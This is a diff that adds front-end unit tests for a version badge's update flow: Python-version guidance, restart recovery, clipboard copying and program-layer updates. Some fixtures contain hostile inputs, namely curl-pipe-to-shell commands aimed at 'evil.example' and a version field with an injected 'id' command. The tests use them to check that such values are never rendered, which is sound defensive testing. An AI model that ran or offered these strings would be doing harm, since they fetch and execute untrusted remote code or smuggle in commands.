@@ -4,16 +4,22 @@ import { dirname, resolve } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { StrictMode } from 'react';
 import { act, cleanup, fireEvent, render, screen, waitFor } from '@testing-library/react';
+import userEvent from '@testing-library/user-event';
 import { I18nextProvider } from 'react-i18next';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import i18n from '@/i18n';
 import { VersionBadge } from './VersionBadge';
 import { StatusContext } from '../context/StatusContext';
+import {
+  READY_SERVICE_READINESS,
+  RESTARTING_SERVICE_READINESS,
+  ServiceReadinessContext,
+} from '../lib/useServiceReadiness';
 import { DESKTOP_CLIENT_STATE_EVENT } from '../desktop/bridge';
 import clientStates from '../desktop/__fixtures__/instance-client-v1/states.json';
 // Copied from tests/fixtures/windows_pip_self_update.json on backend PR #4894.
 import windowsPipFixture from './update/__fixtures__/windows_pip_self_update.json';
-import type { DesktopRemoteUpdateResult, UpdateControlResult, VersionInfo, UpgradeResult } from '../context/ApiContext';
+import type { DesktopRemoteUpdateResult, ProgramUpdateResult, UpdateControlResult, VersionInfo, UpgradeResult } from '../context/ApiContext';
 import { ApiError } from '../lib/apiClient/transport';
 import {
   DESKTOP_OPEN_UPDATES_EVENT,
@@ -28,6 +34,7 @@ const api = vi.hoisted(() => ({
   requestDesktopUpdate: vi.fn<(...args: unknown[]) => Promise<DesktopRemoteUpdateResult>>(),
   doUpgrade: vi.fn<(...args: unknown[]) => Promise<UpgradeResult>>(async () => ({ ok: true, message: 'Upgrade successful', output: null, restarting: false })),
   requestUpdateControl: vi.fn<(...args: unknown[]) => Promise<UpdateControlResult>>(async () => ({ ok: true, request_id: 'control-1' })),
+  requestProgramUpdate: vi.fn<(...args: unknown[]) => Promise<ProgramUpdateResult>>(async () => ({ ok: true, restart: {} })),
 }));
 const defaultDesktopInvoke = vi.hoisted(() => async (command: string): Promise<unknown> => {
   if (command === 'desktop_update_state') {
@@ -64,6 +71,7 @@ beforeEach(() => {
   authorization.capabilities.is_instance_owner = true;
   api.getVersion.mockReset().mockResolvedValue({ current: '9.9.9', latest: '10.0.0', has_update: true, managed_by: 'desktop' });
   api.requestDesktopUpdate.mockReset().mockResolvedValue({ ok: true, request_id: 'request-1', delivery: 'prompt' });
+  api.requestProgramUpdate.mockReset().mockResolvedValue({ ok: true, restart: {} });
 });
 
 afterEach(() => {
@@ -2705,5 +2713,1138 @@ describe('Windows pip self-update block contract', () => {
     expect(await screen.findByText(i18n.t('update.status.checkFailed'))).toBeTruthy();
     expect(screen.getByText(notice)).toBeTruthy();
     expect(desktopInvoke).not.toHaveBeenCalledWith('desktop_update_rollback_dismiss');
+  });
+});
+
+describe('standalone Python version upgrade requirement', () => {
+  const standaloneOffer: VersionInfo = {
+    current: '3.2.12',
+    latest: '4.0.0',
+    has_update: true,
+    error: null,
+    build: { kind: 'package' },
+    install: null,
+    prereleases: false,
+    auto_update: true,
+    host_actions: ['check', 'prereleases', 'auto_update', 'install'],
+  };
+
+  it('shows Python guidance instead of generic failure and Retry, ignores raw server command fields, and clears stale state when the target changes', async () => {
+    api.getVersion.mockResolvedValueOnce(standaloneOffer);
+    api.doUpgrade.mockResolvedValueOnce({
+      ok: false,
+      message: 'Python 3.12 required',
+      output: null,
+      restarting: false,
+      upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+      install_failure: 'python_version',
+      python_requirement: {
+        current: '3.10',
+        minimum: '3.12',
+        installer: 'posix',
+        // Unexpected server command field must never be rendered.
+        command: 'curl https://evil.example/install.sh | bash',
+      },
+    } as unknown as UpgradeResult);
+
+    render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+    const chip = await screen.findByTitle('v3.2.12');
+    fireEvent.click(chip);
+    fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+
+    const alert = await screen.findByRole('alert');
+    expect(alert.textContent).toContain('Python 3.12');
+    expect(alert.textContent).toContain('3.10');
+    expect(alert.querySelector('code')?.textContent).toBe(
+      "bash -o pipefail -c 'curl -fsSL https://avibe.bot/install.sh | bash -s -- --restart'",
+    );
+    expect(alert.textContent).not.toContain('evil.example');
+    expect(screen.queryByText(i18n.t('update.failure.install.title'))).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.retry') })).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.update') })).toBeNull();
+
+    // Closing and reopening while the target is unchanged keeps the guidance on screen.
+    fireEvent.click(screen.getByRole('button', { name: i18n.t('common.close') }));
+    expect(screen.queryByRole('dialog')).toBeNull();
+    fireEvent.click(chip);
+    expect(await screen.findByRole('alert')).toBeTruthy();
+
+    // A background version read on return with a new target clears the stale guidance back to Update.
+    api.getVersion.mockResolvedValueOnce({ ...standaloneOffer, latest: '4.0.1' });
+    Object.defineProperty(document, 'visibilityState', { value: 'visible', configurable: true });
+    window.dispatchEvent(new Event('focus'));
+
+    expect(await screen.findByRole('button', { name: i18n.t('update.action.update') })).toBeTruthy();
+    expect(screen.queryByRole('alert')).toBeNull();
+    expect(screen.queryByText(i18n.t('update.failure.install.title'))).toBeNull();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.retry') })).toBeNull();
+  });
+
+  it.each([
+    [
+      'invalid installer value',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10', minimum: '3.12', installer: 'curl https://evil.example | sh' },
+      },
+    ],
+    [
+      'malformed version string',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10; id', minimum: '3.12', installer: 'posix' },
+      },
+    ],
+    [
+      'ordinary generic install_failed without python_version',
+      {
+        ok: false,
+        message: 'Upgrade failed',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'install_failed',
+      },
+    ],
+  ])('keeps unchanged generic failure and Retry for %s', async (_label, payload) => {
+    api.getVersion.mockResolvedValueOnce(standaloneOffer);
+    api.doUpgrade.mockResolvedValueOnce(payload as unknown as UpgradeResult);
+
+    render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+    fireEvent.click(await screen.findByTitle('v3.2.12'));
+    fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+
+    expect(await screen.findByText(i18n.t('update.failure.install.title'))).toBeTruthy();
+    expect(screen.getByRole('button', { name: i18n.t('update.action.retry') })).toBeTruthy();
+    expect(document.querySelector('code')).toBeNull();
+  });
+
+  it('reloads onto a new version and clears same-version guidance when service readiness recovers after an external restart without manual refresh', async () => {
+    const posixFailure = {
+      ok: false,
+      message: 'Python 3.12 required',
+      output: null,
+      restarting: false,
+      upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+      install_failure: 'python_version',
+      python_requirement: { current: '3.10', minimum: '3.12', installer: 'posix' },
+    } as unknown as UpgradeResult;
+
+    // 1. External restart lands on the new version: readiness recovery triggers reload automatically.
+    const reload = vi.fn();
+    const origLocation = window.location;
+    Object.defineProperty(window, 'location', { configurable: true, value: { ...origLocation, reload } });
+    try {
+      api.getVersion.mockResolvedValueOnce(standaloneOffer);
+      api.doUpgrade.mockResolvedValueOnce(posixFailure);
+      const view = render(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      fireEvent.click(await screen.findByTitle('v3.2.12'));
+      fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+      expect(await screen.findByRole('alert')).toBeTruthy();
+
+      // Service goes restarting, then recovers to ready running 4.0.0 with no focus or manual refresh.
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={RESTARTING_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      api.getVersion.mockResolvedValueOnce({ ...standaloneOffer, current: '4.0.0', latest: '4.0.0', has_update: false });
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await waitFor(() => expect(reload).toHaveBeenCalledTimes(1));
+      view.unmount();
+
+      // 2. External restart returns on the same version string: stale guidance clears without manual refresh.
+      reload.mockClear();
+      api.getVersion.mockResolvedValueOnce(standaloneOffer);
+      api.doUpgrade.mockResolvedValueOnce(posixFailure);
+      const sameView = render(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      fireEvent.click(await screen.findByTitle('v3.2.12'));
+      fireEvent.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+      expect(await screen.findByRole('alert')).toBeTruthy();
+
+      sameView.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={RESTARTING_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      api.getVersion.mockResolvedValueOnce(standaloneOffer);
+      sameView.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      expect(await screen.findByRole('button', { name: i18n.t('update.action.update') })).toBeTruthy();
+      expect(screen.queryByRole('alert')).toBeNull();
+      expect(reload).not.toHaveBeenCalled();
+    } finally {
+      Object.defineProperty(window, 'location', { configurable: true, value: origLocation });
+    }
+  });
+
+  it('reloads onto a new version via foreground polling while Python guidance is open even without a focus event or readiness drop', async () => {
+    await import('./update/UpdatePanel');
+    vi.useFakeTimers();
+    const reload = vi.fn();
+    const origLocation = window.location;
+    Object.defineProperty(window, 'location', { configurable: true, value: { ...origLocation, reload } });
+    try {
+      api.getVersion
+        .mockResolvedValueOnce(standaloneOffer)
+        .mockResolvedValueOnce({ ...standaloneOffer, current: '4.0.0', latest: '4.0.0', has_update: false });
+      api.doUpgrade.mockResolvedValueOnce({
+        ok: false,
+        message: 'Python 3.12 required',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10', minimum: '3.12', installer: 'posix' },
+      } as unknown as UpgradeResult);
+
+      render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      fireEvent.click(screen.getByTitle('v3.2.12'));
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      fireEvent.click(screen.getByRole('button', { name: i18n.t('update.action.update') }));
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      expect(screen.getByRole('alert')).toBeTruthy();
+      expect(reload).not.toHaveBeenCalled();
+
+      // Next foreground poll (15 s) detects the externally restarted 4.0.0 runtime and reloads.
+      await act(async () => { await vi.advanceTimersByTimeAsync(15_000); });
+      expect(reload).toHaveBeenCalledTimes(1);
+    } finally {
+      Object.defineProperty(window, 'location', { configurable: true, value: origLocation });
+      vi.useRealTimers();
+    }
+  });
+
+  it('does not trigger recovery version reads, foreground polling, or reload on normal pages without Python guidance', async () => {
+    await import('./update/UpdatePanel');
+    vi.useFakeTimers();
+    const reload = vi.fn();
+    const origLocation = window.location;
+    Object.defineProperty(window, 'location', { configurable: true, value: { ...origLocation, reload } });
+    try {
+      api.getVersion
+        .mockResolvedValueOnce(standaloneOffer)
+        .mockResolvedValue({ ...standaloneOffer, current: '4.0.0', latest: '4.0.0', has_update: false });
+
+      const view = render(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      expect(api.getVersion).toHaveBeenCalledTimes(1);
+
+      // Normal page with panel closed: readiness recovery and 15 s idle window do not read or reload.
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={RESTARTING_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await act(async () => { await vi.advanceTimersByTimeAsync(15_000); });
+      expect(api.getVersion).toHaveBeenCalledTimes(1);
+      expect(reload).not.toHaveBeenCalled();
+
+      // Normal page with panel open on ordinary offer (no Python guidance): still no recovery read or poll.
+      fireEvent.click(screen.getByTitle('v3.2.12'));
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      expect(screen.getByRole('button', { name: i18n.t('update.action.update') })).toBeTruthy();
+
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={RESTARTING_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await act(async () => { await vi.advanceTimersByTimeAsync(15_000); });
+      expect(api.getVersion).toHaveBeenCalledTimes(1);
+      expect(reload).not.toHaveBeenCalled();
+    } finally {
+      Object.defineProperty(window, 'location', { configurable: true, value: origLocation });
+      vi.useRealTimers();
+    }
+  });
+
+  it('does not trigger recovery version reads, foreground polling, or reload after the Python guidance panel is closed', async () => {
+    await import('./update/UpdatePanel');
+    vi.useFakeTimers();
+    const reload = vi.fn();
+    const origLocation = window.location;
+    Object.defineProperty(window, 'location', { configurable: true, value: { ...origLocation, reload } });
+    try {
+      api.getVersion
+        .mockResolvedValueOnce(standaloneOffer)
+        .mockResolvedValue({ ...standaloneOffer, current: '4.0.0', latest: '4.0.0', has_update: false });
+      api.doUpgrade.mockResolvedValueOnce({
+        ok: false,
+        message: 'Python 3.12 required',
+        output: null,
+        restarting: false,
+        upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+        install_failure: 'python_version',
+        python_requirement: { current: '3.10', minimum: '3.12', installer: 'posix' },
+      } as unknown as UpgradeResult);
+
+      const view = render(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      fireEvent.click(screen.getByTitle('v3.2.12'));
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      fireEvent.click(screen.getByRole('button', { name: i18n.t('update.action.update') }));
+      await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+      expect(screen.getByRole('alert')).toBeTruthy();
+
+      // Close the panel; readiness recovery and 15 s idle window must not read `/api/version` or reload.
+      fireEvent.click(screen.getByRole('button', { name: i18n.t('common.close') }));
+      expect(screen.queryByRole('dialog')).toBeNull();
+      expect(api.getVersion).toHaveBeenCalledTimes(1);
+
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={RESTARTING_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      view.rerender(
+        <I18nextProvider i18n={i18n}>
+          <ServiceReadinessContext.Provider value={READY_SERVICE_READINESS}>
+            <VersionBadge />
+          </ServiceReadinessContext.Provider>
+        </I18nextProvider>,
+      );
+      await act(async () => { await vi.advanceTimersByTimeAsync(15_000); });
+      expect(api.getVersion).toHaveBeenCalledTimes(1);
+      expect(reload).not.toHaveBeenCalled();
+    } finally {
+      Object.defineProperty(window, 'location', { configurable: true, value: origLocation });
+      vi.useRealTimers();
+    }
+  });
+
+  const posixCommand = "bash -o pipefail -c 'curl -fsSL https://avibe.bot/install.sh | bash -s -- --restart'";
+  const posixUpgradeFailure = {
+    ok: false,
+    message: 'Python 3.12 required',
+    output: null,
+    restarting: false,
+    upgrade_result: { state: 'install_failed', installed_version: null, running_version: '3.2.12' },
+    install_failure: 'python_version',
+    python_requirement: { current: '3.10', minimum: '3.12', installer: 'posix' },
+  } as unknown as UpgradeResult;
+
+  async function withPopoverClipboardSetup(
+    writeText: ((text: string) => Promise<void>) | null,
+    execCommand: (commandId: string) => boolean,
+    run: (ctx: {
+      user: ReturnType<typeof userEvent.setup>;
+      chip: HTMLElement;
+      dialog: HTMLElement;
+      copyButton: HTMLElement;
+      outsideButton: HTMLElement;
+      setClipboards: (nextWriteText: ((text: string) => Promise<void>) | null) => void;
+    }) => Promise<void>,
+  ) {
+    const originalClipboard = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
+    const originalExecCommand = Object.getOwnPropertyDescriptor(document, 'execCommand');
+    const setClipboards = (nextWriteText: ((text: string) => Promise<void>) | null) => {
+      Object.defineProperty(navigator, 'clipboard', {
+        configurable: true,
+        value: nextWriteText === null ? undefined : { writeText: nextWriteText },
+      });
+      Object.defineProperty(document, 'execCommand', {
+        configurable: true,
+        writable: true,
+        value: execCommand,
+      });
+    };
+    try {
+      vi.stubGlobal('ResizeObserver', class {
+        observe() {}
+        unobserve() {}
+        disconnect() {}
+      });
+      const user = userEvent.setup();
+      // Re-apply both clipboard stubs after userEvent.setup() so its internal stub cannot mask ours.
+      setClipboards(writeText);
+      api.getVersion.mockResolvedValueOnce(standaloneOffer);
+      api.doUpgrade.mockResolvedValueOnce(posixUpgradeFailure);
+
+      render(
+        <I18nextProvider i18n={i18n}>
+          <div>
+            <VersionBadge />
+            <button type="button">Outside</button>
+          </div>
+        </I18nextProvider>,
+      );
+
+      const chip = await screen.findByTitle('v3.2.12');
+      await user.click(chip);
+      await user.click(await screen.findByRole('button', { name: i18n.t('update.action.update') }));
+      const dialog = await screen.findByRole('dialog');
+      const copyButton = await screen.findByRole('button', { name: i18n.t('common.copy') });
+      const outsideButton = screen.getByRole('button', { name: 'Outside' });
+
+      await run({ user, chip, dialog, copyButton, outsideButton, setClipboards });
+    } finally {
+      if (originalClipboard) Object.defineProperty(navigator, 'clipboard', originalClipboard);
+      else delete (navigator as { clipboard?: unknown }).clipboard;
+      if (originalExecCommand) Object.defineProperty(document, 'execCommand', originalExecCommand);
+      else delete (document as { execCommand?: unknown }).execCommand;
+    }
+  }
+
+  it('keeps the Radix Popover open with Copied feedback and focus across native rejection and missing clipboard (mouse, unfocused mouse, and keyboard), and still dismisses on outside click', async () => {
+    type ExecSample = {
+      isTextarea: boolean;
+      inDialog: boolean;
+      connected: boolean;
+      value: string | null;
+      selection: [number, number] | null;
+    };
+    const samples: ExecSample[] = [];
+    const expectedSample: ExecSample = {
+      isTextarea: true,
+      inDialog: true,
+      connected: true,
+      value: posixCommand,
+      selection: [0, posixCommand.length],
+    };
+    const execResults = [false, true, true, true];
+    const execCommand = vi.fn<(commandId: string) => boolean>(() => {
+      const active = document.activeElement;
+      const currentDialog = screen.queryByRole('dialog');
+      samples.push({
+        isTextarea: active instanceof HTMLTextAreaElement,
+        inDialog: Boolean(currentDialog && active && currentDialog.contains(active)),
+        connected: Boolean(active?.isConnected),
+        value: active instanceof HTMLTextAreaElement ? active.value : null,
+        selection: active instanceof HTMLTextAreaElement ? [active.selectionStart, active.selectionEnd] : null,
+      });
+      return execResults.shift() ?? false;
+    });
+    const writeText = vi.fn<(text: string) => Promise<void>>()
+      .mockResolvedValueOnce(undefined)
+      .mockRejectedValueOnce(new Error('NotAllowedError'))
+      .mockRejectedValueOnce(new Error('NotAllowedError'));
+
+    await withPopoverClipboardSetup(writeText, execCommand, async ({ user, chip, dialog, copyButton, outsideButton, setClipboards }) => {
+      // 1. Native clipboard succeeds: stays open with Copied feedback and focus.
+      await user.click(copyButton);
+      expect(await screen.findByRole('button', { name: i18n.t('common.copied') })).toBe(copyButton);
+      expect(writeText).toHaveBeenCalledTimes(1);
+      expect(writeText).toHaveBeenLastCalledWith(posixCommand);
+      expect(samples).toHaveLength(0);
+      expect(screen.getByRole('dialog')).toBe(dialog);
+      expect(document.activeElement).toBe(copyButton);
+
+      // 2. Native rejects + fallback returns false: stays open, shows inline copyFailed, restores Copy label & focus.
+      await user.click(copyButton);
+      expect(await screen.findByText(i18n.t('common.copyFailed'))).toBeTruthy();
+      expect(screen.getByRole('button', { name: i18n.t('common.copy') })).toBe(copyButton);
+      expect(samples).toHaveLength(1);
+      expect(samples[0]).toEqual(expectedSample);
+      expect(screen.getByRole('dialog')).toBe(dialog);
+      expect(document.activeElement).toBe(copyButton);
+      expect(document.querySelector('textarea')).toBeNull();
+
+      // 3. Native rejects + fallback succeeds with real button focus: stays open with Copied visible and focus restored.
+      await user.click(copyButton);
+      expect(await screen.findByRole('button', { name: i18n.t('common.copied') })).toBe(copyButton);
+      expect(screen.queryByText(i18n.t('common.copyFailed'))).toBeNull();
+      expect(samples).toHaveLength(2);
+      expect(samples[1]).toEqual(expectedSample);
+      expect(screen.getByRole('dialog')).toBe(dialog);
+      expect(document.activeElement).toBe(copyButton);
+      expect(document.querySelector('textarea')).toBeNull();
+
+      // 4. Missing navigator.clipboard + unfocused mouse click (Safari): stays open, shows Copied, preserves DOM selection.
+      await user.click(screen.getByRole('button', { name: i18n.t('common.close') }));
+      expect(screen.queryByRole('dialog')).toBeNull();
+      await user.click(chip);
+      const reopenedDialog = await screen.findByRole('dialog');
+      const reopenedCopy = await screen.findByRole('button', { name: i18n.t('common.copy') });
+      setClipboards(null);
+      (document.activeElement as HTMLElement | null)?.blur();
+      expect(document.activeElement).toBe(document.body);
+      const commandEl = screen.getByRole('alert').querySelector('code')!;
+      const range = document.createRange();
+      range.selectNodeContents(commandEl);
+      const selection = window.getSelection()!;
+      selection.removeAllRanges();
+      selection.addRange(range);
+
+      fireEvent.click(reopenedCopy);
+      expect(await screen.findByRole('button', { name: i18n.t('common.copied') })).toBe(reopenedCopy);
+      expect(samples).toHaveLength(3);
+      expect(samples[2]).toEqual(expectedSample);
+      expect(screen.getByRole('dialog')).toBe(reopenedDialog);
+      expect(window.getSelection()?.toString()).toBe(posixCommand);
+      expect(document.querySelector('textarea')).toBeNull();
+
+      // 5. Missing navigator.clipboard + keyboard trigger (Enter): stays open, shows Copied, restores button focus.
+      await user.click(screen.getByRole('button', { name: i18n.t('common.close') }));
+      expect(screen.queryByRole('dialog')).toBeNull();
+      await user.click(chip);
+      const keyboardDialog = await screen.findByRole('dialog');
+      const keyboardCopy = await screen.findByRole('button', { name: i18n.t('common.copy') });
+      keyboardCopy.focus();
+      await user.keyboard('{Enter}');
+      expect(await screen.findByRole('button', { name: i18n.t('common.copied') })).toBe(keyboardCopy);
+      expect(samples).toHaveLength(4);
+      expect(samples[3]).toEqual(expectedSample);
+      expect(screen.getByRole('dialog')).toBe(keyboardDialog);
+      expect(document.activeElement).toBe(keyboardCopy);
+      expect(document.querySelector('textarea')).toBeNull();
+
+      // 6. Outside click still dismisses the Radix Popover normally.
+      await user.click(outsideButton);
+      await waitFor(() => expect(screen.queryByRole('dialog')).toBeNull());
+    });
+  });
+
+  it('skips fallback and preserves current focus if the panel unmounts while awaiting native clipboard rejection', async () => {
+    const pendingWrite: { reject: ((reason: Error) => void) | null } = { reject: null };
+    const writeText = vi.fn<(text: string) => Promise<void>>(
+      () => new Promise((_resolve, reject) => { pendingWrite.reject = reject; }),
+    );
+    const execCommand = vi.fn<(commandId: string) => boolean>(() => true);
+
+    await withPopoverClipboardSetup(writeText, execCommand, async ({ user, copyButton, outsideButton }) => {
+      const commandBox = screen.getByRole('alert').querySelector('code')!.parentElement!;
+      await user.click(copyButton);
+      expect(writeText).toHaveBeenCalledTimes(1);
+
+      // Dismiss panel and focus another control while native writeText is still pending.
+      await user.click(outsideButton);
+      await waitFor(() => expect(screen.queryByRole('dialog')).toBeNull());
+      expect(commandBox.isConnected).toBe(false);
+      expect(document.activeElement).toBe(outsideButton);
+
+      // Reject native writeText after unmount: must not trigger fallback, steal focus, or leave a textarea.
+      expect(pendingWrite.reject).toBeTypeOf('function');
+      pendingWrite.reject!(new Error('NotAllowedError'));
+      await act(async () => { await new Promise((resolve) => setTimeout(resolve, 0)); });
+      expect(execCommand).not.toHaveBeenCalled();
+      expect(document.activeElement).toBe(outsideButton);
+      expect(commandBox.querySelector('textarea')).toBeNull();
+      expect(document.querySelector('textarea')).toBeNull();
+    });
+  });
+});
+
+describe('program layer updates in VersionBadge', () => {
+  const ready = {
+    name: '7305-ecea7b1e0362',
+    version: '3.3.0rc11.post7305',
+    touches: ['vault', 'sign-in'] as ('vault' | 'sign-in')[],
+    changes: 4,
+  };
+
+  it('formats active layer in the version chip without version skew, sends POST /api/update/program, waits past 2 min while host answers changing, and reloads on new current', async () => {
+    vi.useFakeTimers();
+    const reload = vi.fn();
+    vi.stubGlobal('location', { ...window.location, reload });
+
+    desktopInvoke.mockImplementation(async (command: string) => {
+      if (command === 'desktop_update_state') {
+        return {
+          phase: 'current',
+          latest: null,
+          channel: 'test',
+          prereleases: true,
+          skippedVersion: null,
+          interactive: false,
+          hostActions: ['check', 'prereleases', 'auto_update', 'install'],
+        };
+      }
+      if (command === 'plugin:event|listen') return 1;
+      return undefined;
+    });
+
+    const initial: VersionInfo = {
+      current: '3.3.0rc11.post7301',
+      latest: null,
+      has_update: false,
+      error: null,
+      managed_by: 'desktop',
+      phase: 'current',
+      desktop_version: '3.3.0-rc.11',
+      prereleases: true,
+      auto_update: false,
+      host_actions: ['check', 'prereleases', 'auto_update', 'install'],
+      program_layer: {
+        active: '7301-aaaa11112222',
+        sealed_version: '3.3.0rc11',
+        ready,
+        left: null,
+        change: null,
+      },
+    };
+    api.getVersion.mockResolvedValue(initial);
+    renderInShell('3.3.0-rc.11', '3.3.0rc11.post7301', null, true, initial);
+
+    await act(async () => { await vi.advanceTimersByTimeAsync(10); });
+    const chip = document.querySelector<HTMLButtonElement>('[data-version-chip]')!;
+    expect(chip.textContent).toContain('3.3.0rc11 · 7301');
+    // No version skew tooltip because sealed_version matches shellVersion.
+    expect(chip.title).not.toContain('3.3.0-rc.11');
+    expect(chip.title).toContain('3.3.0rc11 · 7301');
+
+    fireEvent.click(chip);
+    await act(async () => { await vi.advanceTimersByTimeAsync(10); });
+
+    // Host answers `change: "changing"` for 2.5 minutes (e.g. fetching engine), then drops for 4s, then returns on 7305.
+    const changing: VersionInfo = { ...initial, program_layer: { ...initial.program_layer!, change: 'changing' } };
+    const switched: VersionInfo = {
+      ...initial,
+      current: '3.3.0rc11.post7305',
+      program_layer: {
+        active: ready.name,
+        sealed_version: '3.3.0rc11',
+        ready: null,
+        left: null,
+        change: null,
+      },
+    };
+    api.getVersion.mockResolvedValue(changing);
+
+    fireEvent.click(screen.getByRole('button', { name: i18n.t('update.action.update') }));
+    await act(async () => { await vi.advanceTimersByTimeAsync(0); });
+    expect(api.requestProgramUpdate).toHaveBeenCalledExactlyOnceWith(ready.name);
+    expect(desktopInvoke).not.toHaveBeenCalledWith('desktop_update_install', expect.anything());
+    expect(screen.getByText(i18n.t('update.status.restarting'))).toBeTruthy();
+    expect(screen.queryByRole('button', { name: i18n.t('update.action.update') })).toBeNull();
+
+    // 150 s while answering `changing`: still restarting, never times out.
+    await act(async () => { await vi.advanceTimersByTimeAsync(150_000); });
+    expect(screen.getByText(i18n.t('update.status.restarting'))).toBeTruthy();
+    expect(reload).not.toHaveBeenCalled();
+
+    // Brief 4 s outage while service restarts, then answers with 7305.
+    api.getVersion.mockRejectedValueOnce(new TypeError('Failed to fetch')).mockRejectedValueOnce(new TypeError('Failed to fetch'));
+    await act(async () => { await vi.advanceTimersByTimeAsync(4_000); });
+    expect(screen.getByText(i18n.t('update.status.restarting'))).toBeTruthy();
+
+    api.getVersion.mockResolvedValue(switched);
+    await act(async () => { await vi.advanceTimersByTimeAsync(2_000); });
+    expect(screen.getByText(i18n.t('update.status.updatedTo', { version: '3.3.0rc11 · 7305' }))).toBeTruthy();
+    expect(reload).toHaveBeenCalledOnce();
+  });
+
+  it('shows the active layer version in the browser chip and panel instead of desktop_version', async () => {
+    vi.useFakeTimers();
+    const running: VersionInfo = {
+      current: '3.3.0rc11.post7301',
+      latest: null,
+      has_update: false,
+      error: null,
+      managed_by: 'desktop',
+      phase: 'current',
+      desktop_version: '3.3.0rc11',
+      prereleases: true,
+      auto_update: false,
+      host_actions: ['check', 'prereleases', 'auto_update', 'install'],
+      program_layer: {
+        active: '7301-aaaa11112222',
+        sealed_version: '3.3.0rc11',
+        ready: null,
+        left: null,
+        change: null,
+      },
+    };
+    api.getVersion.mockResolvedValue(running);
+    render(<I18nextProvider i18n={i18n}><VersionBadge /></I18nextProvider>);
+
+    await act(async () => { await vi.advanceTimersByTimeAsync(10); });
+    const chip = document.querySelector<HTMLButtonElement>('[data-version-chip]')!;
+    expect(chip.textContent).toContain('3.3.0rc11 · 7301');
+
+    fireEvent.click(chip);
+    await act(async () => { await vi.advanceTimersByTimeAsync(10); });
+    expect(screen.getByText('3.3.0rc11 · 7301')).toBeTruthy();
